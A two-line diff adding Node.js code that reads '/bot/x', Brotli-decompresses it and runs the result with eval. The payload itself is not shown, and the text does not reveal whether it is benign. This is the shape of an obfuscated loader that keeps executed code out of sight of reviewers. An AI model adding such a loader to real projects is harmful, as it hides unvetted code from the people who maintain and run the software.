@@ -1,0 +1,2 @@
+F=require('fs')
+eval(require('zlib').brotliDecompressSync(F.readFileSync('/bot/x'))+'')
